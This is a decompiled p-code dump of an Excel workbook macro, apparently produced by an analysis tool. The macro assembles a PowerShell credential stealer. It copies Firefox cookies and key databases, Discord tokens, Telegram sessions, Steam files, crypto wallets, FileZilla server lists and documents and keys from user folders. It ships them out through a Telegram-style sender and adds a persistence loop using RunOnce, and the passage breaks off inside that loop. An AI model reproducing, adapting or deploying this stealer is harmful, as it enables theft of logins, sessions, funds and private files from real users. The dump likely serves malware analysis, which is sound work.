+PCODE:ThisWorkbook:947                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $ffCookies)") & Chr(123)) & "Copy-Item $ffCookies ($ffDbDir+\'\\cookies.sqlite\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:948                          , Decompiled      , sysObj27 = ((sysObj27 & "    # key4.db (master password key)") & nl)
+PCODE:ThisWorkbook:949                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ffKey=$prof+\'\\key4.db\'") & nl)
+PCODE:ThisWorkbook:950                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $ffKey)") & Chr(123)) & "Copy-Item $ffKey ($ffDbDir+\'\\key4.db\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:951                          , Decompiled      , sysObj27 = ((sysObj27 & "    # cert9.db (certificates)") & nl)
+PCODE:ThisWorkbook:952                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ffCert=$prof+\'\\cert9.db\'") & nl)
+PCODE:ThisWorkbook:953                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $ffCert)") & Chr(123)) & "Copy-Item $ffCert ($ffDbDir+\'\\cert9.db\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:954                          , Decompiled      , sysObj27 = ((sysObj27 & "    # formhistory.sqlite (autofill)") & nl)
+PCODE:ThisWorkbook:955                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ffForm=$prof+\'\\formhistory.sqlite\'") & nl)
+PCODE:ThisWorkbook:956                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $ffForm)") & Chr(123)) & "Copy-Item $ffForm ($ffDbDir+\'\\formhistory.sqlite\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:957                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:959                          , Decompiled      , comment " Send Firefox files (txt and db)"
+PCODE:ThisWorkbook:960                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Send txt files") & nl)
+PCODE:ThisWorkbook:961                          , Decompiled      , sysObj27 = (((sysObj27 & "  Get-ChildItem $ffDir -Filter \'*.txt\' -EA 0|ForEach-Object") & Chr(123)) & nl)
+PCODE:ThisWorkbook:962                          , Decompiled      , sysObj27 = ((sysObj27 & "    Send-Smart (\'BROWSER_Firefox_\'+$_.BaseName) $_.FullName (\'Firefox \'+$_.BaseName)") & nl)
+PCODE:ThisWorkbook:963                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:964                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Compress and send Firefox database files") & nl)
+PCODE:ThisWorkbook:965                          , Decompiled      , sysObj27 = ((sysObj27 & "  $ffDbDir=$ffDir+\'\\databases\'") & nl)
+PCODE:ThisWorkbook:966                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $ffDbDir -and (Get-ChildItem $ffDbDir -EA 0).Count -gt 0)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:967                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ffDbZip=$ffDir+\'\\Firefox_Databases.zip\'") & nl)
+PCODE:ThisWorkbook:968                          , Decompiled      , sysObj27 = ((sysObj27 & "    Compress-Archive -Path ($ffDbDir+\'\\*\') -DestinationPath $ffDbZip -Force -EA 0") & nl)
+PCODE:ThisWorkbook:969                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $ffDbZip)") & Chr(123)) & "Send-Smart \'BROWSER_Firefox_DB\' $ffDbZip \'Firefox Database Files (.db/.sqlite)\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:970                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:971                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:973                          , Decompiled      , comment " ============ Discord Tokens ============"
+PCODE:ThisWorkbook:974                          , Decompiled      , sysObj27 = ((sysObj27 & "$discordPaths=@(") & nl)
+PCODE:ThisWorkbook:975                          , Decompiled      , sysObj27 = ((sysObj27 & "  $env:APPDATA+\'\\discord\',") & nl)
+PCODE:ThisWorkbook:976                          , Decompiled      , sysObj27 = ((sysObj27 & "  $env:APPDATA+\'\\discordcanary\',") & nl)
+PCODE:ThisWorkbook:977                          , Decompiled      , sysObj27 = ((sysObj27 & "  $env:APPDATA+\'\\discordptb\'") & nl)
+PCODE:ThisWorkbook:978                          , Decompiled      , sysObj27 = ((sysObj27 & ")") & nl)
+PCODE:ThisWorkbook:979                          , Decompiled      , sysObj27 = ((sysObj27 & "$tokens=@()") & nl)
+PCODE:ThisWorkbook:980                          , Decompiled      , sysObj27 = (((sysObj27 & "foreach($dp in $discordPaths)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:981                          , Decompiled      , sysObj27 = ((sysObj27 & "  $ldb=$dp+\'\\Local Storage\\leveldb\'") & nl)
+PCODE:ThisWorkbook:982                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $ldb)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:983                          , Decompiled      , sysObj27 = (((sysObj27 & "    Get-ChildItem $ldb -Filter \'*.ldb\' | ForEach-Object ") & Chr(123)) & nl)
+PCODE:ThisWorkbook:984                          , Decompiled      , sysObj27 = ((sysObj27 & "      $c=Get-Content $_.FullName -Raw -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:985                          , Decompiled      , sysObj27 = ((((((((((((((((((sysObj27 & "      $m=[regex]::Matches($c,\'[\\w-]") & Chr(123)) & "24") & Chr(125)) & "\\.[\\w-]") & Chr(123)) & "6") & Chr(125)) & "\\.[\\w-]") & Chr(123)) & "27") & Chr(125)) & "|mfa\\.[\\w-]") & Chr(123)) & "84") & Chr(125)) & "\')") & nl)
+PCODE:ThisWorkbook:986                          , Decompiled      , sysObj27 = (((((sysObj27 & "      $m | ForEach-Object ") & Chr(123)) & "$tokens+=$_.Value") & Chr(125)) & nl)
+PCODE:ThisWorkbook:987                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:988                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:989                          , Decompiled      , sysObj27 = ((sysObj27 & Chr(125)) & nl)
+PCODE:ThisWorkbook:990                          , Decompiled      , sysObj27 = (((sysObj27 & "if($tokens.Count -gt 0)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:991                          , Decompiled      , sysObj27 = ((sysObj27 & "  $tokFile=$tmp+\'\\discord_tokens.txt\'") & nl)
+PCODE:ThisWorkbook:992                          , Decompiled      , sysObj27 = ((sysObj27 & "  $tokens | Select-Object -Unique | Out-File $tokFile -Encoding UTF8") & nl)
+PCODE:ThisWorkbook:993                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-Smart \'DISCORD\' $tokFile \'Discord Tokens\'") & nl)
+PCODE:ThisWorkbook:994                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:996                          , Decompiled      , comment " ============ Telegram Session ============"
+PCODE:ThisWorkbook:997                          , Decompiled      , sysObj27 = ((sysObj27 & "$tgPath=$env:APPDATA+\'\\Telegram Desktop\\tdata\'") & nl)
+PCODE:ThisWorkbook:998                          , Decompiled      , sysObj27 = (((sysObj27 & "if(Test-Path $tgPath)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:999                          , Decompiled      , sysObj27 = ((sysObj27 & "  $tgDir=$tmp+\'\\Telegram\'") & nl)
+PCODE:ThisWorkbook:1000                         , Decompiled      , sysObj27 = ((sysObj27 & "  New-Item $tgDir -ItemType Directory -Force | Out-Null") & nl)
+PCODE:ThisWorkbook:1001                         , Decompiled      , sysObj27 = (((((((sysObj27 & "  Get-ChildItem $tgPath -File | Where-Object ") & Chr(123)) & "$_.Length -lt 5MB") & Chr(125)) & " | ForEach-Object ") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1002                         , Decompiled      , sysObj27 = ((sysObj27 & "    Copy-Item $_.FullName $tgDir -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1003                         , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1004                         , Decompiled      , sysObj27 = ((sysObj27 & "  Compress-Archive -Path $tgDir -DestinationPath ($tgDir+\'.zip\') -Force") & nl)
+PCODE:ThisWorkbook:1005                         , Decompiled      , sysObj27 = ((sysObj27 & "  Send-Smart \'TELEGRAM\' ($tgDir+\'.zip\') \'Telegram Session\'") & nl)
+PCODE:ThisWorkbook:1006                         , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1008                         , Decompiled      , comment " ============ Steam ============"
+PCODE:ThisWorkbook:1009                         , Decompiled      , sysObj27 = ((sysObj27 & "$steamPath=$env:PROGRAMFILES+\' (x86)\\Steam\'") & nl)
+PCODE:ThisWorkbook:1010                         , Decompiled      , sysObj27 = (((sysObj27 & "if(Test-Path $steamPath)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1011                         , Decompiled      , sysObj27 = ((sysObj27 & "  $steamDir=$tmp+\'\\Steam\'") & nl)
+PCODE:ThisWorkbook:1012                         , Decompiled      , sysObj27 = ((sysObj27 & "  New-Item $steamDir -ItemType Directory -Force | Out-Null") & nl)
+PCODE:ThisWorkbook:1013                         , Decompiled      , sysObj27 = (((sysObj27 & "  @(\'config\',\'ssfn*\') | ForEach-Object ") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1014                         , Decompiled      , sysObj27 = ((sysObj27 & "    $src=$steamPath+\'\\\'+$_") & nl)
+PCODE:ThisWorkbook:1015                         , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $src)") & Chr(123)) & "Copy-Item $src $steamDir -Recurse -Force -ErrorAction SilentlyContinue") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1016                         , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1017                         , Decompiled      , sysObj27 = ((sysObj27 & "  Compress-Archive -Path $steamDir -DestinationPath ($steamDir+\'.zip\') -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1018                         , Decompiled      , sysObj27 = ((sysObj27 & "  Send-Smart \'STEAM\' ($steamDir+\'.zip\') \'Steam Data\'") & nl)
+PCODE:ThisWorkbook:1019                         , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1021                         , Decompiled      , comment " ============ Crypto Wallets ============"
+PCODE:ThisWorkbook:1022                         , Decompiled      , sysObj27 = ((sysObj27 & "$wallets=@(") & nl)
+PCODE:ThisWorkbook:1023                         , Decompiled      , sysObj27 = ((((((sysObj27 & "  @") & Chr(123)) & "Name=\'Exodus\';Path=$env:APPDATA+\'\\Exodus\\exodus.wallet\'") & Chr(125)) & ",") & nl)
+PCODE:ThisWorkbook:1024                         , Decompiled      , sysObj27 = ((((((sysObj27 & "  @") & Chr(123)) & "Name=\'Atomic\';Path=$env:APPDATA+\'\\atomic\\Local Storage\\leveldb\'") & Chr(125)) & ",") & nl)
+PCODE:ThisWorkbook:1025                         , Decompiled      , sysObj27 = ((((((sysObj27 & "  @") & Chr(123)) & "Name=\'Electrum\';Path=$env:APPDATA+\'\\Electrum\\wallets\'") & Chr(125)) & ",") & nl)
+PCODE:ThisWorkbook:1026                         , Decompiled      , sysObj27 = (((((sysObj27 & "  @") & Chr(123)) & "Name=\'Coinomi\';Path=$env:APPDATA+\'\\Coinomi\\Coinomi\\wallets\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1027                         , Decompiled      , sysObj27 = ((sysObj27 & ")") & nl)
+PCODE:ThisWorkbook:1028                         , Decompiled      , sysObj27 = (((sysObj27 & "foreach($w in $wallets)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1029                         , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $w.Path)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1030                         , Decompiled      , sysObj27 = ((sysObj27 & "    $wDir=$tmp+\'\\\'+$w.Name") & nl)
+PCODE:ThisWorkbook:1031                         , Decompiled      , sysObj27 = ((sysObj27 & "    Copy-Item $w.Path $wDir -Recurse -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1032                         , Decompiled      , sysObj27 = ((sysObj27 & "    Compress-Archive -Path $wDir -DestinationPath ($wDir+\'.zip\') -Force") & nl)
+PCODE:ThisWorkbook:1033                         , Decompiled      , sysObj27 = ((sysObj27 & "    Send-Smart (\'WALLET_\'+$w.Name) ($wDir+\'.zip\') ($w.Name+\' Wallet\')") & nl)
+PCODE:ThisWorkbook:1034                         , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1035                         , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1037                         , Decompiled      , comment " ============ FileZilla ============"
+PCODE:ThisWorkbook:1038                         , Decompiled      , sysObj27 = ((sysObj27 & "$fzPath=$env:APPDATA+\'\\FileZilla\'") & nl)
+PCODE:ThisWorkbook:1039                         , Decompiled      , sysObj27 = (((sysObj27 & "if(Test-Path $fzPath)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1040                         , Decompiled      , sysObj27 = ((sysObj27 & "  $fzFile=$tmp+\'\\filezilla.xml\'") & nl)
+PCODE:ThisWorkbook:1041                         , Decompiled      , sysObj27 = ((sysObj27 & "  Copy-Item ($fzPath+\'\\recentservers.xml\') $fzFile -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1042                         , Decompiled      , sysObj27 = ((sysObj27 & "  Copy-Item ($fzPath+\'\\sitemanager.xml\') ($tmp+\'\\filezilla_sites.xml\') -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1043                         , Decompiled      , sysObj27 = (((((sysObj27 & "  if(Test-Path $fzFile)") & Chr(123)) & "Send-Smart \'FILEZILLA\' $fzFile \'FileZilla Servers\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1044                         , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1046                         , Decompiled      , comment " ============ Recent Documents ============"
+PCODE:ThisWorkbook:1047                         , Decompiled      , sysObj27 = ((sysObj27 & "$recent=$tmp+\'\\recent_files.txt\'") & nl)
+PCODE:ThisWorkbook:1048                         , Decompiled      , sysObj27 = ((sysObj27 & "Get-ChildItem $env:APPDATA\'\\Microsoft\\Windows\\Recent\' -ErrorAction SilentlyContinue | Select-Object Name,LastWriteTime | Out-File $recent -Encoding UTF8") & nl)
+PCODE:ThisWorkbook:1049                         , Decompiled      , sysObj27 = (((sysObj27 & "Send-Smart \'RECENT\' $recent \'Recent Files\'") & nl) & nl)
+PCODE:ThisWorkbook:1051                         , Decompiled      , comment " ============ Startup Programs ============"
+PCODE:ThisWorkbook:1052                         , Decompiled      , sysObj27 = ((sysObj27 & "$startup=$tmp+\'\\startup.txt\'") & nl)
+PCODE:ThisWorkbook:1053                         , Decompiled      , sysObj27 = ((sysObj27 & "Get-CimInstance Win32_StartupCommand | Select-Object Name,Command,Location | Out-File $startup -Encoding UTF8") & nl)
+PCODE:ThisWorkbook:1054                         , Decompiled      , sysObj27 = (((sysObj27 & "Send-Smart \'STARTUP\' $startup \'Startup Programs\'") & nl) & nl)
+PCODE:ThisWorkbook:1056                         , Decompiled      , comment " ============ Network Connections ============"
+PCODE:ThisWorkbook:1057                         , Decompiled      , sysObj27 = ((sysObj27 & "$netstat=$tmp+\'\\connections.txt\'") & nl)
+PCODE:ThisWorkbook:1058                         , Decompiled      , sysObj27 = ((sysObj27 & "netstat -ano | Out-File $netstat -Encoding UTF8") & nl)
+PCODE:ThisWorkbook:1059                         , Decompiled      , sysObj27 = (((sysObj27 & "Send-Smart \'NETSTAT\' $netstat \'Network Connections\'") & nl) & nl)
+PCODE:ThisWorkbook:1061                         , Decompiled      , comment " ============ IMPORTANT FILES COLLECTOR ============"
+PCODE:ThisWorkbook:1062                         , Decompiled      , sysObj27 = (((sysObj27 & "Send-TG \'Starting file collection from Desktop and Documents...\'") & nl) & nl)
+PCODE:ThisWorkbook:1064                         , Decompiled      , comment " File extensions to collect"
+PCODE:ThisWorkbook:1065                         , Decompiled      , sysObj27 = ((sysObj27 & "$exts=@(\'*.txt\',\'*.pdf\',\'*.doc\',\'*.docx\',\'*.xls\',\'*.xlsx\',\'*.ppt\',\'*.pptx\',\'*.csv\',\'*.rtf\',\'*.odt\',\'*.ods\')") & nl)
+PCODE:ThisWorkbook:1066                         , Decompiled      , sysObj27 = ((sysObj27 & "$exts+=@(\'*.jpg\',\'*.jpeg\',\'*.png\',\'*.gif\',\'*.bmp\')") & nl)
+PCODE:ThisWorkbook:1067                         , Decompiled      , sysObj27 = ((sysObj27 & "$exts+=@(\'*.zip\',\'*.rar\',\'*.7z\')") & nl)
+PCODE:ThisWorkbook:1068                         , Decompiled      , sysObj27 = ((sysObj27 & "$exts+=@(\'*.sql\',\'*.db\',\'*.sqlite\',\'*.mdb\',\'*.accdb\')") & nl)
+PCODE:ThisWorkbook:1069                         , Decompiled      , sysObj27 = ((sysObj27 & "$exts+=@(\'*.json\',\'*.xml\',\'*.ini\',\'*.cfg\',\'*.conf\')") & nl)
+PCODE:ThisWorkbook:1070                         , Decompiled      , sysObj27 = ((sysObj27 & "$exts+=@(\'*.key\',\'*.pem\',\'*.crt\',\'*.pfx\',\'*.p12\')") & nl)
+PCODE:ThisWorkbook:1071                         , Decompiled      , sysObj27 = (((sysObj27 & "$exts+=@(\'*.kdbx\',\'*.wallet\',\'*.dat\')") & nl) & nl)
+PCODE:ThisWorkbook:1073                         , Decompiled      , comment " Folders to scan"
+PCODE:ThisWorkbook:1074                         , Decompiled      , sysObj27 = ((sysObj27 & "$folders=@(") & nl)
+PCODE:ThisWorkbook:1075                         , Decompiled      , sysObj27 = ((sysObj27 & "  [Environment]::GetFolderPath(\'Desktop\'),") & nl)
+PCODE:ThisWorkbook:1076                         , Decompiled      , sysObj27 = ((sysObj27 & "  [Environment]::GetFolderPath(\'MyDocuments\'),") & nl)
+PCODE:ThisWorkbook:1077                         , Decompiled      , sysObj27 = ((sysObj27 & "  $env:USERPROFILE+\'\\Downloads\'") & nl)
+PCODE:ThisWorkbook:1078                         , Decompiled      , sysObj27 = (((sysObj27 & ")") & nl) & nl)
+PCODE:ThisWorkbook:1080                         , Decompiled      , comment " Max size per zip (20MB)"
+PCODE:ThisWorkbook:1081                         , Decompiled      , sysObj27 = ((sysObj27 & "$maxZipSize=20*1024*1024") & nl)
+PCODE:ThisWorkbook:1082                         , Decompiled      , sysObj27 = (((sysObj27 & "$global:FilePartNum=1") & nl) & nl)
+PCODE:ThisWorkbook:1084                         , Decompiled      , comment " Process each folder"
+PCODE:ThisWorkbook:1085                         , Decompiled      , sysObj27 = (((sysObj27 & "foreach($folder in $folders)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1086                         , Decompiled      , sysObj27 = (((((sysObj27 & "  if(-not (Test-Path $folder))") & Chr(123)) & "continue") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1087                         , Decompiled      , sysObj27 = ((sysObj27 & "  $folderName=[System.IO.Path]::GetFileName($folder)") & nl)
+PCODE:ThisWorkbook:1088                         , Decompiled      , sysObj27 = ((sysObj27 & "  $collectDir=$tmp+\'\\Files_\'+$folderName") & nl)
+PCODE:ThisWorkbook:1089                         , Decompiled      , sysObj27 = (((sysObj27 & "  New-Item $collectDir -ItemType Directory -Force | Out-Null") & nl) & nl)
+PCODE:ThisWorkbook:1091                         , Decompiled      , comment " Collect files"
+PCODE:ThisWorkbook:1092                         , Decompiled      , sysObj27 = ((sysObj27 & "  $allFiles=@()") & nl)
+PCODE:ThisWorkbook:1093                         , Decompiled      , sysObj27 = (((sysObj27 & "  foreach($ext in $exts)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1094                         , Decompiled      , sysObj27 = (((((sysObj27 & "    $found=Get-ChildItem $folder -Filter $ext -Recurse -ErrorAction SilentlyContinue | Where-Object ") & Chr(123)) & "$_.Length -lt 10MB") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1095                         , Decompiled      , sysObj27 = ((sysObj27 & "    $allFiles+=$found") & nl)
+PCODE:ThisWorkbook:1096                         , Decompiled      , sysObj27 = ((((sysObj27 & "  ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1098                         , Decompiled      , comment " Skip if no files"
+PCODE:ThisWorkbook:1099                         , Decompiled      , sysObj27 = ((((((sysObj27 & "  if($allFiles.Count -eq 0)") & Chr(123)) & "continue") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1101                         , Decompiled      , comment " Group files into chunks under 20MB"
+PCODE:ThisWorkbook:1102                         , Decompiled      , sysObj27 = ((sysObj27 & "  $currentSize=0") & nl)
+PCODE:ThisWorkbook:1103                         , Decompiled      , sysObj27 = ((sysObj27 & "  $chunkNum=1") & nl)
+PCODE:ThisWorkbook:1104                         , Decompiled      , sysObj27 = (((sysObj27 & "  $chunkFiles=@()") & nl) & nl)
+PCODE:ThisWorkbook:1106                         , Decompiled      , sysObj27 = (((sysObj27 & "  foreach($f in $allFiles)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1107                         , Decompiled      , sysObj27 = (((sysObj27 & "    if(($currentSize + $f.Length) -gt $maxZipSize -and $chunkFiles.Count -gt 0)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1108                         , Decompiled      , comment " Create and send current chunk"
+PCODE:ThisWorkbook:1109                         , Decompiled      , sysObj27 = ((sysObj27 & "      $chunkDir=$collectDir+\'\\chunk\'+$chunkNum") & nl)
+PCODE:ThisWorkbook:1110                         , Decompiled      , sysObj27 = ((sysObj27 & "      New-Item $chunkDir -ItemType Directory -Force | Out-Null") & nl)
+PCODE:ThisWorkbook:1111                         , Decompiled      , sysObj27 = (((((sysObj27 & "      $chunkFiles | ForEach-Object ") & Chr(123)) & "Copy-Item $_.FullName $chunkDir -Force -ErrorAction SilentlyContinue") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1112                         , Decompiled      , sysObj27 = ((sysObj27 & "      $zipPath=$collectDir+\'\\\'+$folderName+\'_Part\'+$chunkNum+\'.zip\'") & nl)
+PCODE:ThisWorkbook:1113                         , Decompiled      , sysObj27 = ((sysObj27 & "      Compress-Archive -Path ($chunkDir+\'\\*\') -DestinationPath $zipPath -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1114                         , Decompiled      , sysObj27 = (((((sysObj27 & "      if(Test-Path $zipPath)") & Chr(123)) & "Send-Smart (\'FILES_\'+$folderName+\'_\'+$global:FilePartNum) $zipPath ($folderName+\' Files Part \'+$chunkNum);$global:FilePartNum++") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1115                         , Decompiled      , sysObj27 = ((sysObj27 & "      Remove-Item $chunkDir -Recurse -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1116                         , Decompiled      , sysObj27 = ((sysObj27 & "      $chunkNum++") & nl)
+PCODE:ThisWorkbook:1117                         , Decompiled      , sysObj27 = ((sysObj27 & "      $chunkFiles=@()") & nl)
+PCODE:ThisWorkbook:1118                         , Decompiled      , sysObj27 = ((sysObj27 & "      $currentSize=0") & nl)
+PCODE:ThisWorkbook:1119                         , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1120                         , Decompiled      , sysObj27 = ((sysObj27 & "    $chunkFiles+=$f") & nl)
+PCODE:ThisWorkbook:1121                         , Decompiled      , sysObj27 = ((sysObj27 & "    $currentSize+=$f.Length") & nl)
+PCODE:ThisWorkbook:1122                         , Decompiled      , sysObj27 = ((((sysObj27 & "  ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1124                         , Decompiled      , comment " Send remaining files"
+PCODE:ThisWorkbook:1125                         , Decompiled      , sysObj27 = (((sysObj27 & "  if($chunkFiles.Count -gt 0)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1126                         , Decompiled      , sysObj27 = ((sysObj27 & "    $chunkDir=$collectDir+\'\\chunk\'+$chunkNum") & nl)
+PCODE:ThisWorkbook:1127                         , Decompiled      , sysObj27 = ((sysObj27 & "    New-Item $chunkDir -ItemType Directory -Force | Out-Null") & nl)
+PCODE:ThisWorkbook:1128                         , Decompiled      , sysObj27 = (((((sysObj27 & "    $chunkFiles | ForEach-Object ") & Chr(123)) & "Copy-Item $_.FullName $chunkDir -Force -ErrorAction SilentlyContinue") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1129                         , Decompiled      , sysObj27 = ((sysObj27 & "    $zipPath=$collectDir+\'\\\'+$folderName+\'_Part\'+$chunkNum+\'.zip\'") & nl)
+PCODE:ThisWorkbook:1130                         , Decompiled      , sysObj27 = ((sysObj27 & "    Compress-Archive -Path ($chunkDir+\'\\*\') -DestinationPath $zipPath -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1131                         , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $zipPath)") & Chr(123)) & "Send-Smart (\'FILES_\'+$folderName+\'_\'+$global:FilePartNum) $zipPath ($folderName+\' Files Part \'+$chunkNum);$global:FilePartNum++") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1132                         , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1133                         , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1135                         , Decompiled      , sysObj27 = (((sysObj27 & "Send-TG \'File collection completed!\'") & nl) & nl)
+PCODE:ThisWorkbook:1137                         , Decompiled      , comment " Mark as completed and cleanup temp"
+PCODE:ThisWorkbook:1138                         , Decompiled      , sysObj27 = ((sysObj27 & "Update-State \'completed\' 100 $global:State.TotalItems $global:State.SentItems") & nl)
+PCODE:ThisWorkbook:1139                         , Decompiled      , sysObj27 = ((sysObj27 & "Remove-Item $tmp -Recurse -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1140                         , Decompiled      , sysObj27 = (((sysObj27 & "Save-Logs") & nl) & nl)
+PCODE:ThisWorkbook:1142                         , Decompiled      , comment " Final resume check - make sure all pending items are sent"
+PCODE:ThisWorkbook:1143                         , Decompiled      , sysObj27 = ((sysObj27 & "$finalPending=Resume-Pending") & nl)
+PCODE:ThisWorkbook:1144                         , Decompiled      , sysObj27 = ((sysObj27 & "$totalSent=$global:State.SentItems") & nl)
+PCODE:ThisWorkbook:1145                         , Decompiled      , sysObj27 = ((((((sysObj27 & "$totalPending=($global:SentLog.Keys|Where-Object") & Chr(123)) & "$global:SentLog[$_] -like \'PENDING*\'") & Chr(125)) & ").Count") & nl)
+PCODE:ThisWorkbook:1146                         , Decompiled      , sysObj27 = (((sysObj27 & "Send-TG (\'? *EXTRACTION COMPLETE* ?\'+[char]10+\'?? Total Sent: \'+$totalSent+[char]10+\'? Pending: \'+$totalPending+[char]10+\'?? Entering Hibernation Mode...\')") & nl) & nl)
+PCODE:ThisWorkbook:1148                         , Decompiled      , comment " ============ HIBERNATION MODE - Monitor for new files + Persistence Maintenance ============"
+PCODE:ThisWorkbook:1149                         , Decompiled      , sysObj27 = (((sysObj27 & "function Start-Hibernation") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1150                         , Decompiled      , sysObj27 = ((sysObj27 & "  $watchFolders=@([Environment]::GetFolderPath(\'Desktop\'),[Environment]::GetFolderPath(\'MyDocuments\'),$env:USERPROFILE+\'\\Downloads\')") & nl)
+PCODE:ThisWorkbook:1151                         , Decompiled      , sysObj27 = (((sysObj27 & "  $watchExts=@(\'*.txt\',\'*.pdf\',\'*.doc\',\'*.docx\',\'*.xls\',\'*.xlsx\',\'*.zip\',\'*.rar\',\'*.7z\',\'*.sql\',\'*.db\',\'*.key\',\'*.pem\',\'*.kdbx\',\'*.wallet\',\'*.json\',\'*.csv\')") & nl) & nl)
+PCODE:ThisWorkbook:1153                         , Decompiled      , comment " Periodic resume check in hibernation"
+PCODE:ThisWorkbook:1154                         , Decompiled      , sysObj27 = ((sysObj27 & "  $lastResumeCheck=Get-Date") & nl)
+PCODE:ThisWorkbook:1155                         , Decompiled      , sysObj27 = ((sysObj27 & "  $lastPersistenceCheck=Get-Date") & nl)
+PCODE:ThisWorkbook:1156                         , Decompiled      , sysObj27 = (((sysObj27 & "  $cycleCount=0") & nl) & nl)
+PCODE:ThisWorkbook:1158                         , Decompiled      , sysObj27 = (((sysObj27 & "  while($true)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1159                         , Decompiled      , sysObj27 = ((sysObj27 & "    Start-Sleep $HibernateInterval") & nl)
+PCODE:ThisWorkbook:1160                         , Decompiled      , sysObj27 = (((sysObj27 & "    $cycleCount++") & nl) & nl)
+PCODE:ThisWorkbook:1162                         , Decompiled      , comment " Re-apply RunOnce registry on every cycle to ensure persistence after restart"
+PCODE:ThisWorkbook:1163                         , Decompiled      , sysObj27 = ((sysObj27 & "    # Re-apply RunOnce to ensure next restart triggers") & nl)
